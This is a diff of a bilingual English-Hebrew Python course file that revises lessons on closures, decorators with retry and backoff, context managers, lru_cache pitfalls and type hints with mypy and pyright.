+        en: `<p>A <strong>closure</strong> is a nested function that uses variables of the function around it. It captures the <em>variable</em> itself (Python keeps it in an object called a cell), and not the value the variable had when the function was defined. The value is looked up when the inner function <em>runs</em>. Try to guess what the first loop prints:</p>
 <pre>handlers = [lambda: print(env) for env in ["dev", "staging", "prod"]]
 for h in handlers: h()
 # prod
@@ -519,16 +575,18 @@ handlers = [lambda env=env: print(env) for env in ["dev", "staging", "prod"]]
 # Fix 2: functools.partial
 from functools import partial
 handlers = [partial(print, env) for env in ["dev", "staging", "prod"]]</pre>
-<p>The same bug appears with threads and callbacks: <code>for host in hosts: pool.submit(lambda: ssh(host))</code> may SSH into the last host several times. Pass arguments explicitly: <code>pool.submit(ssh, host)</code>.</p>
-<p>To <em>assign</em> to an enclosing variable use <code>nonlocal</code> (or <code>global</code> for module scope); without it, assignment creates a new local and reading it first raises <code>UnboundLocalError</code>.</p>
+<p>By the time the handlers run, the loop is over and <code>env</code> is <code>"prod"</code>, and all three look at the same variable. Both fixes work by saving the value early: a default argument is evaluated at definition time, and <code>partial</code> stores its argument at once.</p>
+<p>In real code the bug usually comes with threads and callbacks. <code>for host in hosts: pool.submit(lambda: ssh(host))</code> may SSH into the last host several times and skip others. Pass the argument explicitly: <code>pool.submit(ssh, host)</code>.</p>
+<p>Reading an outer variable just works. To <em>assign</em> to it you need <code>nonlocal</code>, or <code>global</code> for a variable of the module:</p>
 <pre>def make_counter():
     n = 0
     def inc():
         nonlocal n
         n += 1
         return n
-    return inc</pre>`,
-        he: `<p><strong>closure</strong> היא פונקציה מקוננת שזוכרת משתנים מה-scope העוטף. היא תופסת את ה-<em>משתנה</em> (cell), לא את הערך שלו בזמן ההגדרה. החיפוש קורה כשהפונקציה הפנימית <em>רצה</em>.</p>
+    return inc</pre>
+<p>Without <code>nonlocal</code>, the assignment would make <code>n</code> a new local variable, and reading it first would raise <code>UnboundLocalError</code>. Now you have a function that builds and returns another function with memory. That's all a decorator is.</p>`,
+        he: `<p><strong>closure</strong> היא פונקציה מקוננת שמשתמשת במשתנים של הפונקציה שעוטפת אותה. היא תופסת את ה-<em>משתנה</em> עצמו (Python שומר אותו באובייקט שנקרא cell), ולא את הערך שהיה לו כשהפונקציה הוגדרה. הערך נקרא רק כשהפונקציה הפנימית <em>רצה</em>. נסה לנחש מה הלולאה הראשונה מדפיסה:</p>
 <pre>handlers = [lambda: print(env) for env in ["dev", "staging", "prod"]]
 for h in handlers: h()
 # prod
@@ -540,21 +598,23 @@ handlers = [lambda env=env: print(env) for env in ["dev", "staging", "prod"]]
 # Fix 2: functools.partial
 from functools import partial
 handlers = [partial(print, env) for env in ["dev", "staging", "prod"]]</pre>
-<p>אותו באג מופיע עם threads ו-callbacks: <code>for host in hosts: pool.submit(lambda: ssh(host))</code> עלול להתחבר ב-SSH לשרת האחרון כמה פעמים. העבר ארגומנטים במפורש: <code>pool.submit(ssh, host)</code>.</p>
-<p>כדי <em>להשים</em> למשתנה עוטף משתמשים ב-<code>nonlocal</code> (או ב-<code>global</code> ל-scope של המודול); בלי זה, השמה יוצרת משתנה מקומי חדש, וקריאה שלו לפני ההשמה זורקת <code>UnboundLocalError</code>.</p>
+<p>כשה-handlers רצים הלולאה כבר נגמרה ו-<code>env</code> הוא <code>"prod"</code>, ושלושתם מסתכלים על אותו משתנה. שני התיקונים שומרים את הערך מוקדם: ברירת מחדל מחושבת בזמן ההגדרה, ו-<code>partial</code> שומר את הארגומנט שלו מיד.</p>
+<p>בקוד אמיתי הבאג מגיע בדרך כלל עם threads ו-callbacks. השורה <code>for host in hosts: pool.submit(lambda: ssh(host))</code> עלולה להתחבר ב-SSH לשרת האחרון כמה פעמים ולדלג על אחרים. העבר את הארגומנט במפורש: <code>pool.submit(ssh, host)</code>.</p>
+<p>קריאה של משתנה חיצוני פשוט עובדת. כדי <em>להשים</em> לתוכו צריך <code>nonlocal</code>, או <code>global</code> כשהמשתנה שייך למודול:</p>
 <pre>def make_counter():
     n = 0
     def inc():
         nonlocal n
         n += 1
         return n
-    return inc</pre>`
+    return inc</pre>
+<p>בלי <code>nonlocal</code>, ההשמה הייתה הופכת את <code>n</code> למשתנה מקומי חדש, וקריאה שלו לפני ההשמה הייתה זורקת <code>UnboundLocalError</code>. עכשיו יש לך פונקציה שבונה ומחזירה פונקציה אחרת עם זיכרון. decorator הוא לא יותר מזה.</p>`
       }
     },
     {
-      h: { en: "Decorators: wraps, parameters, retry with backoff, timing", he: "Decorators: wraps, פרמטרים, retry עם backoff ומדידת זמן" },
+      h: { en: "Decorators: adding timing and retries without touching the function", he: "Decorators: להוסיף מדידת זמן ו-retry בלי לגעת בפונקציה" },
       body: {
-        en: `<p><code>@deco</code> above <code>def f</code> means <code>f = deco(f)</code>. A decorator takes a function and returns a (usually wrapping) function. Always use <code>functools.wraps</code>: it copies <code>__name__</code>, <code>__doc__</code>, <code>__module__</code>, <code>__qualname__</code> and sets <code>__wrapped__</code>, so logs, metrics labels, pytest, FastAPI/Typer signature inspection and debuggers see the real function.</p>
+        en: `<p>Writing <code>@deco</code> above <code>def f</code> means <code>f = deco(f)</code>. A decorator takes a function and returns a function, usually one that wraps the original. The next sample has two of them. <code>timed</code> is the basic shape. <code>retry</code> takes options, so it needs one more layer:</p>
 <pre>import functools, logging, random, time
 log = logging.getLogger(__name__)
 
@@ -588,13 +648,16 @@ def retry(*, attempts=5, base=0.2, cap=10.0, on=(ConnectionError, TimeoutError))
 @retry(attempts=4, on=(ConnectionError,))
 @timed
 def fetch_instance_metadata(): ...</pre>
+<p>In <code>retry</code>, the outer function takes the options and returns the real decorator. The decorator takes the function and returns the wrapper. The wrapper takes the arguments of each call and runs the loop. The waiting time doubles on each attempt up to <code>cap</code>, and picking a random value below it ("full jitter") stops many clients from retrying at the same moment.</p>
+<p>Both wrappers use <code>functools.wraps</code>, and so should you. It copies <code>__name__</code>, <code>__doc__</code>, <code>__module__</code> and <code>__qualname__</code>, and sets <code>__wrapped__</code>. Without it, logs, metric labels, pytest, debuggers and the signature inspection of FastAPI/Typer all see a function called <code>wrapper</code>.</p>
+<p>Three things to check when you use such a decorator:</p>
 <ul>
-<li>Three layers for a parameterized decorator: factory (takes options) ← decorator (takes fn) ← wrapper (takes call args).</li>
-<li>Order matters: decorators apply bottom-up. Above, each retry attempt is timed separately; swap them to time the whole retry loop.</li>
-<li>Retry only idempotent operations, only on transient errors, with exponential backoff and jitter, and a total cap. In production prefer a maintained library (<code>tenacity</code>, <code>stamina</code>) or the client's own retry config (boto3, urllib3 <code>Retry</code>).</li>
-<li>Async functions need an <code>async def wrapper</code> that <code>await</code>s and uses <code>asyncio.sleep</code>; a sync wrapper around a coroutine function just returns the coroutine unretried.</li>
-</ul>`,
-        he: `<p><code>@deco</code> מעל <code>def f</code> פירושו <code>f = deco(f)</code>. decorator מקבל פונקציה ומחזיר פונקציה (בדרך כלל עוטפת). תמיד השתמש ב-<code>functools.wraps</code>: הוא מעתיק את <code>__name__</code>, <code>__doc__</code>, <code>__module__</code>, <code>__qualname__</code> וקובע <code>__wrapped__</code>, כך שלוגים, תוויות של metrics, pytest, בדיקת החתימה של FastAPI ו-Typer ו-debuggers רואים את הפונקציה האמיתית.</p>
+<li><strong>Order.</strong> Decorators apply from the bottom up. Here every attempt is timed separately. Swap the two lines, and you time the whole retry loop.</li>
+<li><strong>What you retry.</strong> Only idempotent operations, only on transient errors, with exponential backoff, jitter and a total cap. In production prefer a maintained library (<code>tenacity</code>, <code>stamina</code>) or the client's own retry settings (boto3, urllib3 <code>Retry</code>).</li>
+<li><strong>Async.</strong> A coroutine function needs an <code>async def wrapper</code> that uses <code>await</code> and <code>asyncio.sleep</code>. A sync wrapper only returns the coroutine, and nothing is ever retried.</li>
+</ul>
+<p>A decorator wraps a whole function. When only a few lines need something to happen before and after them, there is <code>with</code>.</p>`,
+        he: `<p>הכתיבה <code>@deco</code> מעל <code>def f</code> פירושה <code>f = deco(f)</code>. decorator מקבל פונקציה ומחזיר פונקציה, בדרך כלל כזאת שעוטפת את המקורית. בדוגמה הבאה יש שניים. <code>timed</code> הוא הצורה הבסיסית. <code>retry</code> מקבל אפשרויות, ולכן הוא צריך שכבה נוספת:</p>
 <pre>import functools, logging, random, time
 log = logging.getLogger(__name__)
 
@@ -628,18 +691,22 @@ def retry(*, attempts=5, base=0.2, cap=10.0, on=(ConnectionError, TimeoutError))
 @retry(attempts=4, on=(ConnectionError,))
 @timed
 def fetch_instance_metadata(): ...</pre>
+<p>ב-<code>retry</code>, הפונקציה החיצונית מקבלת את האפשרויות ומחזירה את ה-decorator האמיתי. ה-decorator מקבל את הפונקציה ומחזיר את ה-wrapper. ה-wrapper מקבל את הארגומנטים של כל קריאה ומריץ את הלולאה. זמן ההמתנה מוכפל בכל ניסיון עד <code>cap</code>, ובחירה של ערך אקראי מתחתיו ("full jitter") מונעת מהרבה clients לנסות שוב באותו רגע.</p>
+<p>שני ה-wrappers משתמשים ב-<code>functools.wraps</code>, וכך כדאי לעשות תמיד. הוא מעתיק את <code>__name__</code>, <code>__doc__</code>, <code>__module__</code> ו-<code>__qualname__</code>, וקובע את <code>__wrapped__</code>. בלעדיו, הלוגים, התוויות של metrics, ה-debuggers, pytest וגם בדיקת החתימה של FastAPI ו-Typer רואים כולם פונקציה בשם <code>wrapper</code>.</p>
+<p>שלושה דברים לבדוק כשמשתמשים ב-decorator כזה:</p>
 <ul>
-<li>ל-decorator עם פרמטרים יש שלוש שכבות: factory (מקבל אפשרויות) ← decorator (מקבל את הפונקציה) ← wrapper (מקבל את הארגומנטים של הקריאה).</li>
-<li>הסדר חשוב: decorators מופעלים מלמטה למעלה. בדוגמה, כל ניסיון של retry נמדד בנפרד; אם מחליפים את הסדר, נמדדת כל לולאת ה-retry.</li>
-<li>עושים retry רק לפעולות idempotent, רק על שגיאות זמניות, עם exponential backoff ו-jitter ותקרה כוללת. בפרודקשן עדיף ספרייה מתוחזקת (<code>tenacity</code>, <code>stamina</code>) או את הגדרות ה-retry של ה-client עצמו (boto3, ה-<code>Retry</code> של urllib3).</li>
-<li>פונקציות async צריכות <code>async def wrapper</code> שעושה <code>await</code> ומשתמש ב-<code>asyncio.sleep</code>; wrapper סינכרוני סביב פונקציית coroutine פשוט מחזיר את ה-coroutine בלי שום retry.</li>
-</ul>`
+<li><strong>הסדר.</strong> decorators מופעלים מלמטה למעלה. כאן כל ניסיון נמדד בנפרד. אם תחליף בין שתי השורות, תמדוד את כל לולאת ה-retry.</li>
+<li><strong>על מה עושים retry.</strong> רק על פעולות idempotent, רק על שגיאות זמניות, עם exponential backoff ו-jitter ותקרה כוללת. בפרודקשן עדיפה ספרייה מתוחזקת (<code>tenacity</code>, <code>stamina</code>) או הגדרות ה-retry של ה-client עצמו (boto3, ה-<code>Retry</code> של urllib3).</li>
+<li><strong>async.</strong> פונקציית coroutine צריכה <code>async def wrapper</code> שמשתמש ב-<code>await</code> וב-<code>asyncio.sleep</code>. wrapper סינכרוני רק מחזיר את ה-coroutine, ושום retry לא קורה.</li>
+</ul>
+<p>decorator עוטף פונקציה שלמה. כשרק כמה שורות צריכות שמשהו יקרה לפניהן ואחריהן, יש <code>with</code>.</p>`
       }
     },
     {
-      h: { en: "Context managers and caching: with, @contextmanager, ExitStack, lru_cache", he: "Context managers ו-caching: with, @contextmanager, ExitStack, lru_cache" },
+      h: { en: "Cleaning up for sure, and remembering results", he: "לנקות בוודאות, ולזכור תוצאות" },
       body: {
-        en: `<p><code>with</code> calls <code>__enter__</code>, runs the block, and always calls <code>__exit__(exc_type, exc, tb)</code>, even on exceptions or <code>return</code>. <code>contextlib.contextmanager</code> turns a generator into one: code before <code>yield</code> is enter, after it is exit. Put the exit part in <code>finally</code> or it is skipped when the block raises.</p>
+        en: `<p><code>with</code> calls <code>__enter__</code>, runs the block, and always calls <code>__exit__(exc_type, exc, tb)</code>, even when the block raises or returns early. You rarely need to write that class yourself. <code>contextlib.contextmanager</code> turns a generator into a context manager: the code before <code>yield</code> is the entry, and the code after it is the exit.</p>
+<p>There is one trap. If the block raises, the exception appears at the <code>yield</code> line, so cleanup code must sit in a <code>finally</code> or an <code>except</code>, or it's skipped. Look for that in <code>atomic_write</code>, which never leaves a half-written file:</p>
 <pre>from contextlib import contextmanager, ExitStack
 import os, tempfile, time
 
@@ -663,17 +730,20 @@ with atomic_write("/etc/myapp/config.json") as f:
 with ExitStack() as stack:
     files = [stack.enter_context(open(p)) for p in paths]
     stack.callback(log.info, "all files closed")</pre>
-<p>Other useful ones: <code>contextlib.suppress(FileNotFoundError)</code>, <code>contextlib.chdir</code> (3.11+), <code>threading.Lock()</code>, <code>tempfile.TemporaryDirectory()</code>, <code>asynccontextmanager</code> + <code>async with</code>.</p>
-<p><strong><code>functools.lru_cache(maxsize=1024)</code> / <code>functools.cache</code></strong> (unbounded, 3.9+) memoize by arguments. Pitfalls:</p>
+<p>If anything fails, the temporary file is deleted and the old config stays as it was. <code>ExitStack</code>, at the end of the sample, solves another problem: when you don't know in advance how many resources you'll open, it collects them and closes all of them in reverse order.</p>
+<p>Other context managers worth knowing are <code>contextlib.suppress(FileNotFoundError)</code>, <code>contextlib.chdir</code> (3.11+), <code>threading.Lock()</code>, <code>tempfile.TemporaryDirectory()</code>, and <code>asynccontextmanager</code> with <code>async with</code>.</p>
+<p>The last tool here is a decorator you get for free. <strong><code>functools.lru_cache(maxsize=1024)</code></strong> and <strong><code>functools.cache</code></strong> (no limit, 3.9+) remember results by argument. They are one line to add, and they fail in ways that take a week to notice:</p>
 <ul>
-<li>Arguments must be hashable (no dicts/lists).</li>
-<li><code>@cache</code> on a function called with unbounded distinct args (user ids, URLs) is a memory leak.</li>
-<li>On a method, <code>self</code> is part of the key: the cache keeps every instance alive forever. Use <code>functools.cached_property</code> for per-instance values, or cache a module-level function.</li>
-<li>No TTL: cached config, tokens or DNS answers go stale. Expired credentials cached forever are a classic 3 a.m. incident.</li>
-<li>Per process: 9 gunicorn workers have 9 separate caches. Mutable return values are shared between callers.</li>
-<li>Inspect with <code>f.cache_info()</code> → <code>CacheInfo(hits=..., misses=..., maxsize=..., currsize=...)</code>; clear with <code>f.cache_clear()</code> (and in tests).</li>
-</ul>`,
-        he: `<p><code>with</code> קורא ל-<code>__enter__</code>, מריץ את הבלוק, ותמיד קורא ל-<code>__exit__(exc_type, exc, tb)</code>, גם כשיש exception או <code>return</code>. <code>contextlib.contextmanager</code> הופך generator ל-context manager: הקוד לפני ה-<code>yield</code> הוא הכניסה, והקוד אחריו הוא היציאה. שים את חלק היציאה ב-<code>finally</code>, אחרת הוא מדולג כשהבלוק זורק.</p>
+<li>The arguments must be hashable, so no dicts or lists.</li>
+<li><code>@cache</code> on a function that keeps getting new arguments (user ids, URLs) is a memory leak.</li>
+<li>On a method, <code>self</code> is part of the key, so the cache keeps every instance alive. Use <code>functools.cached_property</code> for a value per instance, or cache a function of the module.</li>
+<li>There is no TTL. Cached config, tokens and DNS answers go stale, and expired credentials that were cached forever are a classic 3 a.m. incident.</li>
+<li>The cache belongs to one process, so 9 gunicorn workers have 9 of them. Callers also share the returned object, which matters if it's mutable.</li>
+</ul>
+<p>To see how a cache behaves, call <code>f.cache_info()</code>, which returns <code>CacheInfo(hits=..., misses=..., maxsize=..., currsize=...)</code>. Clear it with <code>f.cache_clear()</code>, also between tests.</p>
+<p>So the log task ended without a bigger machine: a few small generators, and a Counter that pulls one line at a time. What to remember is that <code>yield</code> is a pause button, a closure keeps the variable and not its value, and <code>with</code> is a promise to clean up. When one core isn't enough for the 50 GB, continue to <a href="#/lesson/py-gil-free-threading">the GIL and free-threading</a>. Pausing functions is also the idea behind <a href="#/lesson/py-asyncio-deep">asyncio</a>.</p>`,
+        he: `<p><code>with</code> קורא ל-<code>__enter__</code>, מריץ את הבלוק, ותמיד קורא ל-<code>__exit__(exc_type, exc, tb)</code>, גם כשהבלוק זורק או עושה return מוקדם. כמעט אף פעם לא צריך לכתוב את המחלקה הזאת לבד. <code>contextlib.contextmanager</code> הופך generator ל-context manager: הקוד לפני ה-<code>yield</code> הוא הכניסה, והקוד אחריו הוא היציאה.</p>
+<p>יש מלכודת אחת. אם הבלוק זורק, ה-exception מופיע בשורה של ה-<code>yield</code>, ולכן קוד הניקוי חייב לשבת ב-<code>finally</code> או ב-<code>except</code>, אחרת מדלגים עליו. חפש את זה ב-<code>atomic_write</code>, שאף פעם לא משאיר קובץ כתוב למחצה:</p>
 <pre>from contextlib import contextmanager, ExitStack
 import os, tempfile, time
 
@@ -697,16 +767,18 @@ with atomic_write("/etc/myapp/config.json") as f:
 with ExitStack() as stack:
     files = [stack.enter_context(open(p)) for p in paths]
     stack.callback(log.info, "all files closed")</pre>
-<p>עוד כמה שימושיים: <code>contextlib.suppress(FileNotFoundError)</code>, <code>contextlib.chdir</code> (מגרסה 3.11), <code>threading.Lock()</code>, <code>tempfile.TemporaryDirectory()</code>, ו-<code>asynccontextmanager</code> יחד עם <code>async with</code>.</p>
-<p><strong><code>functools.lru_cache(maxsize=1024)</code> ו-<code>functools.cache</code></strong> (בלי הגבלה, מגרסה 3.9) שומרים תוצאות לפי הארגומנטים. מלכודות:</p>
+<p>אם משהו נכשל, הקובץ הזמני נמחק וה-config הישן נשאר כמו שהיה. ה-<code>ExitStack</code> שבסוף הדוגמה פותר בעיה אחרת: כשלא יודעים מראש כמה משאבים ייפתחו, הוא אוסף אותם וסוגר את כולם בסדר הפוך.</p>
+<p>עוד context managers שכדאי להכיר: <code>contextlib.suppress(FileNotFoundError)</code>, <code>contextlib.chdir</code> (מגרסה 3.11), <code>threading.Lock()</code>, <code>tempfile.TemporaryDirectory()</code>, ו-<code>asynccontextmanager</code> יחד עם <code>async with</code>.</p>
+<p>הכלי האחרון כאן הוא decorator מוכן. <strong><code>functools.lru_cache(maxsize=1024)</code></strong> ו-<strong><code>functools.cache</code></strong> (בלי הגבלה, מגרסה 3.9) זוכרים תוצאות לפי הארגומנטים. מוסיפים אותם בשורה אחת, והם נכשלים בדרכים שלוקח שבוע לשים לב אליהן:</p>
 <ul>
-<li>הארגומנטים חייבים להיות hashable (בלי dicts ו-lists).</li>
-<li><code>@cache</code> על פונקציה שנקראת עם אינסוף ארגומנטים שונים (user ids, URLs) הוא דליפת זיכרון.</li>
-<li>על מתודה, ה-<code>self</code> הוא חלק מהמפתח: ה-cache שומר כל מופע בחיים לנצח. לערכים לכל מופע השתמש ב-<code>functools.cached_property</code>, או שים cache על פונקציה ברמת המודול.</li>
-<li>אין TTL: config, tokens או תשובות DNS ב-cache מתיישנים. credentials שפגו ונשמרו ב-cache לנצח הם תקלה קלאסית של 3 בלילה.</li>
-<li>לכל process בנפרד: ל-9 workers של gunicorn יש 9 caches נפרדים. ערכי החזרה mutable משותפים בין כל הקוראים.</li>
-<li>בודקים עם <code>f.cache_info()</code> ← <code>CacheInfo(hits=..., misses=..., maxsize=..., currsize=...)</code>; מנקים עם <code>f.cache_clear()</code> (גם בבדיקות).</li>
-</ul>`
+<li>הארגומנטים חייבים להיות hashable, כלומר בלי dicts ו-lists.</li>
+<li><code>@cache</code> על פונקציה שמקבלת כל הזמן ארגומנטים חדשים (user ids, URLs) הוא דליפת זיכרון.</li>
+<li>במתודה, <code>self</code> הוא חלק מהמפתח, ולכן ה-cache מחזיק כל מופע בחיים. לערך אחד לכל מופע השתמש ב-<code>functools.cached_property</code>, או שים cache על פונקציה ברמת המודול.</li>
+<li>אין TTL. config, tokens ותשובות DNS שנשמרו מתיישנים, ו-credentials שפגו ונשארו ב-cache לנצח הם תקלה קלאסית של 3 בלילה.</li>
+<li>ה-cache שייך ל-process אחד, ולכן ל-9 workers של gunicorn יש 9 כאלה. הקוראים גם חולקים את האובייקט שחוזר, וזה חשוב אם הוא mutable.</li>
+</ul>
+<p>כדי לראות איך cache מתנהג קוראים ל-<code>f.cache_info()</code>, שמחזיר <code>CacheInfo(hits=..., misses=..., maxsize=..., currsize=...)</code>. מנקים אותו עם <code>f.cache_clear()</code>, גם בין בדיקות.</p>
+<p>משימת הלוגים נגמרה בלי מכונה גדולה יותר: כמה generators קטנים, ו-Counter שמושך שורה אחת בכל פעם. מה לזכור: <code>yield</code> הוא כפתור pause, closure שומרת את המשתנה ולא את הערך שלו, ו-<code>with</code> הוא הבטחה לנקות. כשליבה אחת לא מספיקה ל-50 GB, המשך לשיעור על <a href="#/lesson/py-gil-free-threading">ה-GIL ו-free-threading</a>. פונקציות שיודעות לעצור באמצע הן גם הרעיון שמאחורי <a href="#/lesson/py-asyncio-deep">asyncio</a>.</p>`
       }
     }
   ],
@@ -738,7 +810,7 @@ def sq(x): return x*x
     },
     {
       q: { en: "Write a decorator that retries a function with exponential backoff. What would you be careful about?", he: "כתוב decorator שעושה retry לפונקציה עם exponential backoff. ממה תיזהר?" },
-      a: { en: "A three-layer parameterized decorator: retry(attempts, base, cap, on=exceptions) returns deco(fn), which returns a functools.wraps'd wrapper looping over attempts, catching only the listed transient exceptions, sleeping random.uniform(0, min(cap, base * 2**i)) (full jitter) and re-raising after the last attempt. Care points: only retry idempotent operations (or use idempotency keys); never catch broad Exception (you would retry bugs and KeyboardInterrupt-like cases); cap total time so you stay inside the caller's deadline; log each retry with the attempt number; avoid retry storms when every layer retries (3 layers x 3 retries = 27 calls); write an async version with asyncio.sleep for coroutines; respect Retry-After on 429/503.", he: "decorator עם פרמטרים בשלוש שכבות: retry(attempts, base, cap, on=exceptions) מחזיר deco(fn), שמחזיר wrapper עטוף ב-functools.wraps שרץ בלולאה על הניסיונות, תופס רק את ה-exceptions הזמניים שהוגדרו, ישן random.uniform(0, min(cap, base * 2**i)) (full jitter) וזורק מחדש אחרי הניסיון האחרון. נקודות זהירות: retry רק לפעולות idempotent (או עם idempotency keys); אף פעם לא לתפוס Exception כללי (תעשה retry לבאגים); תקרה לזמן הכולל כדי להישאר בתוך ה-deadline של הקורא; לוג לכל retry עם מספר הניסיון; להימנע מסערת retries כשכל שכבה עושה retry (3 שכבות כפול 3 retries זה 27 קריאות); גרסת async עם asyncio.sleep ל-coroutines; לכבד Retry-After ב-429/503." }
+      a: { en: "A three-layer parameterized decorator: retry(attempts, base, cap, on=exceptions) returns deco(fn), which returns a functools.wraps'd wrapper looping over attempts, catching only the listed transient exceptions, sleeping random.uniform(0, min(cap, base * 2**i)) (full jitter) and re-raising after the last attempt. Care points: only retry idempotent operations (or use idempotency keys); never catch broad Exception (you would retry bugs); cap total time so you stay inside the caller's deadline; log each retry with the attempt number; avoid retry storms when every layer retries (3 layers x 3 retries = 27 calls); write an async version with asyncio.sleep for coroutines; respect Retry-After on 429/503.", he: "decorator עם פרמטרים בשלוש שכבות: retry(attempts, base, cap, on=exceptions) מחזיר deco(fn), שמחזיר wrapper עטוף ב-functools.wraps שרץ בלולאה על הניסיונות, תופס רק את ה-exceptions הזמניים שהוגדרו, ישן random.uniform(0, min(cap, base * 2**i)) (full jitter) וזורק מחדש אחרי הניסיון האחרון. נקודות זהירות: retry רק לפעולות idempotent (או עם idempotency keys); אף פעם לא לתפוס Exception כללי (תעשה retry לבאגים); תקרה לזמן הכולל כדי להישאר בתוך ה-deadline של הקורא; לוג לכל retry עם מספר הניסיון; להימנע מסערת retries כשכל שכבה עושה retry (3 שכבות כפול 3 retries זה 27 קריאות); גרסת async עם asyncio.sleep ל-coroutines; לכבד Retry-After ב-429/503." }
     }
   ],
   quiz: [
@@ -787,21 +859,28 @@ INFRA.lessons.push({
     en: "Type hints are checked by tools (mypy, pyright) before runtime and ignored by the interpreter at runtime. Use them everywhere inside your code; at the boundaries where untrusted data enters (HTTP, env, files, queues) parse it once with pydantic into typed objects. Dataclasses for internal records, pydantic for external input, Protocol for 'anything with these methods'.",
     he: "Type hints נבדקים על ידי כלים (mypy, pyright) לפני הריצה, וה-interpreter מתעלם מהם בזמן ריצה. משתמשים בהם בכל מקום בתוך הקוד; בגבולות שבהם נכנס מידע לא אמין (HTTP, משתני סביבה, קבצים, תורים) מפענחים אותו פעם אחת עם pydantic לאובייקטים עם טיפוסים. dataclasses לרשומות פנימיות, pydantic לקלט חיצוני, ו-Protocol ל'כל דבר שיש לו את המתודות האלה'."
   },
+  intro: {
+    en: `<p>A teammate posts to your internal scaling API, and the service asks Kubernetes for 33 replicas. They wanted to double 3. You open the handler and find a function with a clear signature: <code>replicas: int</code>. The request carried <code>"3"</code>, a string, and Python was perfectly happy to double a string.</p>
+<p>So what is a type hint worth, if it didn't stop this? A lot, once you know which job it does and which tool does the other job. By the end of this lesson you'll be able to let a checker find bugs before deploy, reject bad input at the door with one model, and add types to an old codebase without stopping the team.</p>`,
+    he: `<p>מישהו מהצוות שולח בקשה ל-API הפנימי של ה-scaling, והשירות מבקש מ-Kubernetes 33 replicas. הכוונה הייתה להכפיל 3. אתה פותח את ה-handler ומוצא פונקציה עם חתימה ברורה: <code>replicas: int</code>. בבקשה הגיע <code>"3"</code>, מחרוזת, ול-Python לא הייתה שום בעיה להכפיל מחרוזת.</p>
+<p>אז מה שווה type hint, אם הוא לא עצר את זה? הרבה, כשיודעים איזו עבודה הוא עושה ואיזה כלי עושה את העבודה השנייה. בסוף השיעור תדע לתת ל-checker למצוא באגים לפני ה-deploy, לדחות קלט לא תקין בכניסה עם model אחד, ולהוסיף טיפוסים לקוד ישן בלי לעצור את הצוות.</p>`
+  },
   analogy: {
     en: "Type hints are the labels on cables in a server room: the electricians (mypy, pyright, your IDE) read them during the planning review and shout when someone plans to plug a 48V cable into a 12V port. But the labels do not stop anyone from physically plugging it in at 3 a.m. Pydantic is the fuse box at the building's entrance: every cable coming from outside gets measured once, and anything out of spec is rejected before it reaches the racks.",
     he: "Type hints הם התוויות על הכבלים בחדר השרתים: החשמלאים (mypy, pyright, ה-IDE שלך) קוראים אותן בסקירת התכנון וצועקים כשמישהו מתכנן לחבר כבל של 48V לשקע של 12V. אבל התוויות לא מונעות מאף אחד לחבר אותו פיזית ב-3 בלילה. Pydantic הוא לוח החשמל בכניסה לבניין: כל כבל שמגיע מבחוץ נמדד פעם אחת, וכל מה שלא עומד במפרט נדחה לפני שהוא מגיע לארונות."
   },
   sections: [
     {
-      h: { en: "What type hints do, and what they do NOT do", he: "מה type hints עושים, ומה הם לא עושים" },
+      h: { en: "What a type hint does, and what it doesn't", he: "מה type hint עושה, ומה הוא לא עושה" },
       body: {
-        en: `<p>Annotations are stored as metadata (<code>f.__annotations__</code>) and otherwise <strong>ignored at runtime</strong>. This runs happily:</p>
+        en: `<p>Python stores annotations as metadata, in <code>f.__annotations__</code>, and otherwise <strong>ignores them at runtime</strong>. Here is the bug from the opening in two lines. Compare what the interpreter does with what mypy says:</p>
 <pre>def scale(replicas: int) -&gt; int:
     return replicas * 2
 
 scale("3")        # returns '33': no error at runtime
                   # mypy: error: Argument 1 to "scale" has incompatible type "str"; expected "int"  [arg-type]</pre>
-<p>The value comes from a <strong>static checker</strong> in the editor and in CI, which finds whole classes of bugs before deploy: <code>None</code> where a value is required (the number one finding when typing a legacy codebase), wrong argument order, misspelled attributes, forgotten <code>await</code>, missing cases in a <code>match</code>.</p>
+<p>The interpreter returned <code>'33'</code> without a word. The comment below it shows where hints pay off: a <strong>static checker</strong> reads the code without running it, in your editor and in CI. It finds whole families of bugs before deploy: <code>None</code> where a value is required (the number one finding when you add types to a legacy codebase), arguments in the wrong order, misspelled attributes, a forgotten <code>await</code>, a missing case in a <code>match</code>.</p>
+<p>The two established checkers are mypy and pyright. The row about unannotated functions is the one that surprises people:</p>
 <table>
 <tr><th></th><th>mypy</th><th>pyright</th></tr>
 <tr><td>Written in</td><td>Python (compiled with mypyc)</td><td>TypeScript (Node); powers Pylance in VS Code</td></tr>
@@ -809,15 +888,25 @@ scale("3")        # returns '33': no error at runtime
 <tr><td>Default on unannotated functions</td><td>Skips their bodies unless <code>--check-untyped-defs</code></td><td>Infers and checks them</td></tr>
 <tr><td>Plugins</td><td>Yes (Django, pydantic, SQLAlchemy)</td><td>No plugins; relies on standard typing features</td></tr>
 </table>
-<p>Newer Rust-based checkers (Astral's <code>ty</code>, Meta's <code>pyrefly</code>) appeared in 2025 and are much faster; check their maturity before making them the CI gate. Modern syntax to know: <code>list[int]</code> and <code>dict[str, int]</code> (3.9+), <code>X | None</code> instead of <code>Optional[X]</code> (3.10+), <code>Self</code> (3.11+), PEP 695 generics <code>def first[T](xs: list[T]) -&gt; T</code> and <code>type Json = dict[str, "Json"] | list["Json"] | str | int | float | bool | None</code> (3.12+). In 3.14, annotations are evaluated lazily (PEP 649/749), so forward references no longer need quotes.</p>
-<blockquote>⚠️ Production tip: <code>Optional[int]</code> means "int or None", not "optional argument". A parameter is optional only if it has a default.</blockquote>`,
-        he: `<p>Annotations נשמרות כ-metadata (<code>f.__annotations__</code>), ומעבר לזה <strong>מתעלמים מהן בזמן ריצה</strong>. הקוד הזה רץ בלי בעיה:</p>
+<p>So a clean mypy run on old code may only mean that mypy skipped it. Two newer checkers written in Rust, Astral's <code>ty</code> and Meta's <code>pyrefly</code>, appeared in 2025 and are much faster. Both have stable releases now, but compare their findings with your current checker on your own code before one of them becomes the CI gate.</p>
+<p>The syntax also became lighter over the years. This is what you'll see in modern code:</p>
+<ul>
+<li>3.9+: <code>list[int]</code> and <code>dict[str, int]</code>.</li>
+<li>3.10+: <code>X | None</code> instead of <code>Optional[X]</code>.</li>
+<li>3.11+: <code>Self</code>.</li>
+<li>3.12+ (PEP 695): generics such as <code>def first[T](xs: list[T]) -&gt; T</code>, and <code>type Json = dict[str, "Json"] | list["Json"] | str | int | float | bool | None</code>.</li>
+<li>3.14+ (PEP 649/749): annotations are evaluated lazily, so forward references no longer need quotes.</li>
+</ul>
